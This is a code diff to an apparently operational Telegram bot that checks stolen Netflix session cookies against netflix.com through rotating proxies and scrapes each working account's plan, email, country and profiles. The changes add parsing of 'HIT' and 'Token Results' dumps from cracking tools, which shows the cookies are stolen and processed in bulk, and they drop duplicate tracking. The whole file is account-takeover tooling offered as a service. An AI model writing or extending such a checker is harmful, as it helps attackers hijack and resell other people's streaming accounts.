@@ -25,10 +25,17 @@ import urllib3
 from urllib3.exceptions import InsecureRequestWarning
 urllib3.disable_warnings(InsecureRequestWarning)
 from bs4 import BeautifulSoup
-from http.server import BaseHTTPRequestHandler, HTTPServer
 from http.client import RemoteDisconnected
 from requests.exceptions import ConnectionError, RequestException
 from telegram.ext import Updater, CommandHandler, MessageHandler, Filters
+from telegram.error import (
+    NetworkError,
+    TimedOut,
+    RetryAfter,
+    Unauthorized,
+    BadRequest,
+    TelegramError,
+)
 from pymongo import MongoClient, ReturnDocument
 from pymongo.errors import PyMongoError
 
@@ -171,6 +178,7 @@ def extract_info(response_text):
             r'"localizedPlanName"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,'
             r'\s*"value"\s*:\s*"([^"]+)"'
         ),
+        "planName": r'"(?:planName|membershipPlan|currentPlan)"\s*:\s*"([^"]+)"',
         "emailAddress": r'"emailAddress"\s*:\s*"([^"]+)"',
         "countryOfSignup": r'"countryOfSignup"\s*:\s*"([^"]+)"',
         "memberSince": r'"memberSince"\s*:\s*"([^"]+)"',
@@ -181,6 +189,8 @@ def extract_info(response_text):
     for key, pattern in patterns.items():
         match = re.search(pattern, response_text)
         result[key] = decode_hex_escapes(match.group(1)) if match else None
+    if not result.get("localizedPlanName") and result.get("planName"):
+        result["localizedPlanName"] = result["planName"]
     return result
 
 
@@ -246,6 +256,46 @@ def get_next_proxy():
     return proxy
 
 
+def _cookie_obj(name, value):
+    return {
+        "domain": ".netflix.com",
+        "flag": "TRUE",
+        "path": "/",
+        "secure": True,
+        "expiration": "0",
+        "name": name,
+        "value": value.strip().strip('"').strip("'"),
+    }
+
+
+def _extract_named_cookies(text):
+    """Pull NetflixId / SecureNetflixId / nfvdid from free-form text (HIT reports etc)."""
+    header_cookies = []
+    flat = text.replace("\r", "\n")
+    for name in ("NetflixId", "SecureNetflixId", "nfvdid"):
+        # allow optional label like "Cookie: NetflixId=..." or bullet prefixes
+        pattern = r"(?:^|[;\s\n•\-\*])" + name + r"=([^\s;\n\r]+)"
+        m = re.search(pattern, flat, flags=re.IGNORECASE)
+        if m:
+            val = m.group(1).strip().strip('"').strip("'")
+            # drop trailing punctuation that sometimes sticks from reports
+            val = val.rstrip(".,)|\u2013\u2014")
+            if val:
+                header_cookies.append(_cookie_obj(name if name != "netflixid" else "NetflixId", val))
+    # normalize name casing from IGNORECASE match
+    fixed = []
+    for c in header_cookies:
+        n = c["name"]
+        if n.lower() == "netflixid":
+            c["name"] = "NetflixId"
+        elif n.lower() == "securenetflixid":
+            c["name"] = "SecureNetflixId"
+        elif n.lower() == "nfvdid":
+            c["name"] = "nfvdid"
+        fixed.append(c)
+    return fixed
+
+
 def load_cookies(data):
     if isinstance(data, (bytes, bytearray)):
         text = data.decode("utf-8", errors="ignore")
@@ -262,24 +312,10 @@ def load_cookies(data):
     except Exception:
         pass
 
-    # Cookie-header / key=value form: NetflixId=...; SecureNetflixId=...
-    header_cookies = []
-    # also accept pure single-line NetflixId=...
     flat = text.replace("\r", "\n")
-    # pull every Name=Value for known keys (value may contain = and %)
-    for name in ("NetflixId", "SecureNetflixId", "nfvdid"):
-        pattern = r"(?:^|[;\s\n])" + name + r"=([^;\n\r]+)"
-        m = re.search(pattern, flat)
-        if m:
-            header_cookies.append({
-                "domain": ".netflix.com",
-                "flag": "TRUE",
-                "path": "/",
-                "secure": True,
-                "expiration": "0",
-                "name": name,
-                "value": m.group(1).strip().strip('"').strip("'"),
-            })
+
+    # Cookie-header / key=value / HIT-report "• Cookie: NetflixId=..."
+    header_cookies = _extract_named_cookies(flat)
     if header_cookies and any(c["name"] == "NetflixId" for c in header_cookies):
         return header_cookies
 
@@ -290,18 +326,22 @@ def load_cookies(data):
             continue
         if " |" in line:
             line = line.split(" |")[0].strip()
+        # strip common report labels
+        line2 = re.sub(
+            r"^(?:[•\-\*]?\s*)?(?:Cookie|Netflix\s*Cookie)\s*:\s*",
+            "",
+            line,
+            flags=re.IGNORECASE,
+        ).strip()
         # single-line name=value
-        if re.match(r"^(NetflixId|SecureNetflixId|nfvdid)=", line):
-            name, value = line.split("=", 1)
-            cookies.append({
-                "domain": ".netflix.com",
-                "flag": "TRUE",
-                "path": "/",
-                "secure": True,
-                "expiration": "0",
-                "name": name.strip(),
-                "value": value.strip().strip('"').strip("'"),
-            })
+        if re.match(r"^(NetflixId|SecureNetflixId|nfvdid)=", line2, flags=re.IGNORECASE):
+            name, value = line2.split("=", 1)
+            name = name.strip()
+            if name.lower() == "netflixid":
+                name = "NetflixId"
+            elif name.lower() == "securenetflixid":
+                name = "SecureNetflixId"
+            cookies.append(_cookie_obj(name, value))
             continue
         if "\t" in line:
             fields = line.split("\t")
@@ -547,10 +587,6 @@ def _first_bool(text, patterns):
 
 
 def check_single_cookie(cookies):
-    fingerprint = cookie_fingerprint(cookies)
-    if fingerprint and fingerprint in SEEN_FINGERPRINTS:
-        return {"status": "duplicate", "message": "Duplicate cookie fingerprint"}
-
     session = requests.Session()
     session.trust_env = False
     session.headers.update({
@@ -635,26 +671,46 @@ def check_single_cookie(cookies):
 
             video_quality = _first_str(page, [
                 r'videoQuality"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
-                r'"(?:videoQuality|maxVideoQuality)"\s*:\s*"([^"]+)"',
-                r'"quality"\s*:\s*"([^"]+)"',
+                r'"(?:videoQuality|maxVideoQuality|videoQualityLabel)"\s*:\s*"([^"]+)"',
+                r'"maxVideoResolution"\s*:\s*"([^"]+)"',
+                r'"quality"\s*:\s*"((?:UHD|HD|SD|HD720p|HD1080p|4K)[^"]*)"',
             ]) or "Unknown"
             max_streams = _first_str(page, [
                 r'maxStreams"\s*:\s*\{\s*"fieldType"\s*:\s*"Numeric"\s*,\s*"value"\s*:\s*([^,}]+)',
-                r'"(?:maxStreams|streamLimit)"\s*:\s*"?(\d+)"?',
+                r'"(?:maxStreams|streamLimit|streams)"\s*:\s*"?(\d+)"?',
             ]) or "?"
+            # map common plan names to streams/quality when page omits them
+            plan_l = (plan or "").lower()
+            if max_streams == "?":
+                if "premium" in plan_l or "premium" in page.lower()[:5000]:
+                    max_streams = "4"
+                elif "standard" in plan_l:
+                    max_streams = "2"
+                elif "basic" in plan_l or "mobile" in plan_l or "ads" in plan_l:
+                    max_streams = "1"
+            if video_quality == "Unknown":
+                if "premium" in plan_l or "uhd" in plan_l or "4k" in plan_l:
+                    video_quality = "UHD"
+                elif "standard" in plan_l:
+                    video_quality = "HD"
+                elif "mobile" in plan_l:
+                    video_quality = "SD"
+                elif "basic" in plan_l:
+                    video_quality = "HD720p"
 
             # profiles: count unique profileName / Profile typename names
             profile_names = []
             for pat in (
                 r'"profileName"\s*:\s*"([^"]+)"',
                 r'"profileName"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
+                r'"__typename"\s*:\s*"Profile"[^}]{0,400}"name"\s*:\s*"([^"]+)"',
             ):
                 for found in re.findall(pat, page):
                     if found and found not in profile_names:
                         profile_names.append(found)
             for m in re.finditer(r'"__typename"\s*:\s*"Profile"', page):
                 snippet = page[m.start(): m.start() + 1200]
-                nm = re.search(r'"name"\s*:\s*"([^"]+)"', snippet)
+                nm = re.search(r'"(?:name|profileName)"\s*:\s*"([^"]+)"', snippet)
                 if nm and nm.group(1) not in profile_names:
                     profile_names.append(nm.group(1))
             profiles = str(len(profile_names)) if profile_names else "?"
@@ -731,25 +787,8 @@ def check_single_cookie(cookies):
                 r'"creditBalance"\s*:\s*"?(\d+)"?',
             ])
 
-            # Extra members: section flag + slots
-            show_extra = _first_bool(page, [
-                r'"showExtraMemberSection"\s*:\s*\{\s*"fieldType"\s*:\s*"Boolean"\s*,\s*"value"\s*:\s*(true|false)',
-                r'"showExtraMemberSection"\s*:\s*(true|false)',
-            ])
-            if show_extra is None and "EXTRA_MEMBER" in page:
-                show_extra = True
-            extra_member_slots = _first_str(page, [
-                r'"availableExtraMemberSlots"\s*:\s*"?(\d+)"?',
-                r'"extraMemberSlots?"\s*:\s*"?(\d+)"?',
-                r'"maxExtraMembers"\s*:\s*"?(\d+)"?',
-                r'"extraMemberSlotCount"\s*:\s*"?(\d+)"?',
-                r'"remainingExtraMemberSlots"\s*:\s*"?(\d+)"?',
-                r'"extraMembersRemaining"\s*:\s*"?(\d+)"?',
-                r'"numberOfExtraMembers"\s*:\s*"?(\d+)"?',
-                r'"extraMemberCount"\s*:\s*"?(\d+)"?',
-            ])
-
-            extra_members = False
+            # Extra members: real slot count only (never force "1")
+            combined_page = page
             em_page = ""
             try:
                 em_resp = session.get(
@@ -759,44 +798,54 @@ def check_single_cookie(cookies):
                     proxies=request_proxies,
                 )
                 if em_resp.status_code in (200, 302) and not is_netflix_login_url(em_resp.url or ""):
-                    extra_members = True
                     em_page = em_resp.text or ""
+                    combined_page = page + "\n" + em_page
             except Exception:
                 pass
 
-            if show_extra is True:
-                extra_members = True
-            if not extra_members and "EXTRA_MEMBER" in page:
-                extra_members = True
+            # available / remaining slots (prefer remaining)
+            extra_member_slots = _first_str(combined_page, [
+                r'"availableExtraMemberSlots"\s*:\s*"?(\d+)"?',
+                r'"remainingExtraMemberSlots"\s*:\s*"?(\d+)"?',
+                r'"extraMembersRemaining"\s*:\s*"?(\d+)"?',
+                r'"slotsRemaining"\s*:\s*"?(\d+)"?',
+                r'"extraMemberSlotsRemaining"\s*:\s*"?(\d+)"?',
+            ])
+            used_slots = _first_str(combined_page, [
+                r'"usedExtraMemberSlots"\s*:\s*"?(\d+)"?',
+                r'"currentExtraMembers"\s*:\s*"?(\d+)"?',
+                r'"activeExtraMembers"\s*:\s*"?(\d+)"?',
+                r'"extraMemberCount"\s*:\s*"?(\d+)"?',
+                r'"numberOfExtraMembers"\s*:\s*"?(\d+)"?',
+            ])
+            max_em = _first_str(combined_page, [
+                r'"maxExtraMembers"\s*:\s*"?(\d+)"?',
+                r'"extraMemberLimit"\s*:\s*"?(\d+)"?',
+                r'"extraMemberSlotCount"\s*:\s*"?(\d+)"?',
+                r'"extraMemberSlots"\s*:\s*"?(\d+)"?',
+            ])
+            if extra_member_slots is None and max_em is not None:
+                try:
+                    if used_slots is not None:
+                        extra_member_slots = str(max(0, int(max_em) - int(used_slots)))
+                    else:
+                        # max alone is capacity, not "remaining" — only use if no better signal
+                        extra_member_slots = None
+                except Exception:
+                    extra_member_slots = None
 
-            if extra_member_slots is None and em_page:
-                extra_member_slots = _first_str(em_page, [
-                    r'"availableExtraMemberSlots"\s*:\s*"?(\d+)"?',
-                    r'"extraMemberSlots?"\s*:\s*"?(\d+)"?',
-                    r'"maxExtraMembers"\s*:\s*"?(\d+)"?',
-                    r'"remainingExtraMemberSlots"\s*:\s*"?(\d+)"?',
-                    r'"slotsRemaining"\s*:\s*"?(\d+)"?',
-                    r'"slotCount"\s*:\s*"?(\d+)"?',
-                ])
-            # count existing extra members mentioned on page
+            # Extra Members Yes only when account actually has extra members in use
+            # Extra Member Slots = remaining available slots (0 = none left / none found)
+            extra_members = False
+            try:
+                if used_slots is not None and int(used_slots) > 0:
+                    extra_members = True
+            except Exception:
+                pass
+            # do not set Yes from showExtraMemberSection / remaining slots alone
+
             if extra_member_slots is None:
-                used = _first_str(page + em_page, [
-                    r'"usedExtraMemberSlots"\s*:\s*"?(\d+)"?',
-                    r'"currentExtraMembers"\s*:\s*"?(\d+)"?',
-                    r'"activeExtraMembers"\s*:\s*"?(\d+)"?',
-                ])
-                max_em = _first_str(page + em_page, [
-                    r'"maxExtraMembers"\s*:\s*"?(\d+)"?',
-                    r'"extraMemberLimit"\s*:\s*"?(\d+)"?',
-                ])
-                if max_em is not None:
-                    try:
-                        if used is not None:
-                            extra_member_slots = str(max(0, int(max_em) - int(used)))
-                        else:
-                            extra_member_slots = max_em
-                    except Exception:
-                        extra_member_slots = max_em
+                extra_member_slots = "0"
 
             # sensible defaults when Netflix omits keys but membership is clear
             if membership == "CURRENT_MEMBER":
@@ -809,14 +858,11 @@ def check_single_cookie(cookies):
                 if free_trial is None:
                     free_trial = False
                 if household_active is None:
-                    # household restriction usually surfaces as on_hold / playback false
                     household_active = True if on_hold is not True else False
                 if account_owner is None:
                     account_owner = True
             if on_hold is None:
                 on_hold = False
-            if extra_member_slots is None:
-                extra_member_slots = "1" if extra_members else "0"
             if profiles == "?" and membership == "CURRENT_MEMBER":
                 profiles = "1"
 
@@ -836,9 +882,6 @@ def check_single_cookie(cookies):
                     mint_error = "token minted but browser session not accepted ({})".format(verify_info)
             except Exception as exc:
                 mint_error = str(exc)
-
-            if fingerprint:
-                SEEN_FINGERPRINTS.add(fingerprint)
 
             return {
                 "status": "working",
@@ -1020,6 +1063,34 @@ def split_cookie_bundles(raw):
         raw = raw.decode("utf-8", errors="ignore")
     text = str(raw).replace("\r\n", "\n").replace("\r", "\n")
 
+    # HIT / Token Results reports: one NetflixId per HIT block
+    # Example lines: "• Cookie: NetflixId=..." or "Cookie: NetflixId=..."
+    hit_pattern = re.compile(
+        r"(?:^|[•\-\*\s])Cookie\s*:\s*NetflixId=([^\s;\n\r]+)",
+        flags=re.IGNORECASE | re.MULTILINE,
+    )
+    hit_vals = hit_pattern.findall(text)
+    if not hit_vals:
+        # also catch bare "NetflixId=..." repeated many times in report dumps
+        # but only when the file looks like a results report
+        if re.search(r"(?i)HIT\s*#|Token Results|Phone Login|PC Login", text):
+            hit_vals = re.findall(
+                r"(?:^|[;\s\n•\-\*])NetflixId=([^\s;\n\r]+)",
+                text,
+                flags=re.IGNORECASE,
+            )
+    if hit_vals:
+        bundles = []
+        seen = set()
+        for val in hit_vals:
+            val = val.strip().strip('"').strip("'").rstrip(".,)|")
+            if not val or val in seen:
+                continue
+            seen.add(val)
+            bundles.append([_cookie_obj("NetflixId", val)])
+        if bundles:
+            return bundles
+
     # Prefer splitting on repeated Netscape headers
     parts = re.split(r'(?m)(?=^# Netscape HTTP Cookie File)', text)
     parts = [p.strip() for p in parts if p.strip()]
@@ -1045,7 +1116,7 @@ def split_cookie_bundles(raw):
                 is_nf = True
             elif len(fields) >= 6 and fields[-2] == "NetflixId":
                 is_nf = True
-        if re.match(r"^NetflixId=", stripped):
+        if re.match(r"^(?:Cookie\s*:\s*)?NetflixId=", stripped, flags=re.IGNORECASE):
             is_nf = True
         if is_nf and current:
             c = load_cookies("\n".join(current))
@@ -1080,9 +1151,6 @@ def reply_result(status_msg, result, update, context):
         return
     if result["status"] == "expired":
         status_msg.edit_text("EXPIRED -- {}".format(result.get("message", "")))
-        return
-    if result["status"] == "duplicate":
-        status_msg.edit_text("DUPLICATE -- {}".format(result.get("message", "")))
         return
     status_msg.edit_text("ERROR -- {}".format(result.get("message", "")))
 
@@ -1404,24 +1472,15 @@ def status(update, context):
     bal = get_credits(uid)
     bal_s = "unlimited (admin)" if is_admin(uid) else str(bal)
     update.message.reply_text(
-        "Mode: {}\nCredits: {}\nSeen fingerprints: {}\nProxies: {}\nBulk running: {}\nQueue: {}".format(
+        "Mode: {}\nCredits: {}\nProxies: {}\nBulk running: {}\nQueue: {}".format(
             get_mode(uid) or "idle",
             bal_s,
-            len(SEEN_FINGERPRINTS),
             len(VALID_PROXIES),
             "yes" if BULK_RUNNING else "no",
             len(BULK_QUEUE),
         ),
         reply_markup=main_keyboard(update.effective_user.id),
     )
-
-
-def clear_fingerprints(update, context):
-    if not is_admin(update.effective_user.id):
-        update.message.reply_text("Admin only.")
-        return
-    SEEN_FINGERPRINTS.clear()
-    update.message.reply_text("Fingerprints cleared.")
 
 
 def cmd_credits(update, context):
@@ -1858,8 +1917,6 @@ def handle_text(update, context):
             "View user balance:\n/credits <user_id>\n\nExample:\n/credits 123456789"
         )
         return
-    if norm in ("clear", "/clear"):
-        return clear_fingerprints(update, context)
     if norm in ("help", "/help", "/start", "start") or low.endswith("help") or low.endswith("start"):
         return start(update, context)
 
@@ -1946,35 +2003,12 @@ def main():
     dp.add_handler(CommandHandler("chk", cmd_chk))
     dp.add_handler(CommandHandler("bulk", cmd_bulk))
     dp.add_handler(CommandHandler("status", status))
-    dp.add_handler(CommandHandler("clear", clear_fingerprints))
     dp.add_handler(CommandHandler("cancel", cmd_cancel))
     dp.add_handler(CommandHandler("credits", cmd_credits))
     dp.add_handler(CommandHandler("grant", cmd_grant))
     dp.add_handler(CommandHandler("setcredits", cmd_setcredits))
     dp.add_handler(MessageHandler(Filters.document, handle_document))
     dp.add_handler(MessageHandler(Filters.text & ~Filters.command, handle_text))
-
-    class _Health(BaseHTTPRequestHandler):
-        def do_GET(self):
-            self.send_response(200)
-            self.send_header("Content-Type", "text/plain")
-            self.end_headers()
-            self.wfile.write(b"ok")
-
-        def do_HEAD(self):
-            self.send_response(200)
-            self.end_headers()
-
-        def log_message(self, fmt, *args):
-            return
-
-    def _serve_health():
-        port = int(os.environ.get("PORT", "10000"))
-        HTTPServer(("0.0.0.0", port), _Health).serve_forever()
-
-    threading.Thread(target=_serve_health, daemon=True).start()
-    print("[*] health on port {}".format(os.environ.get("PORT", "10000")))
-
     updater.start_polling()
     updater.idle()
 
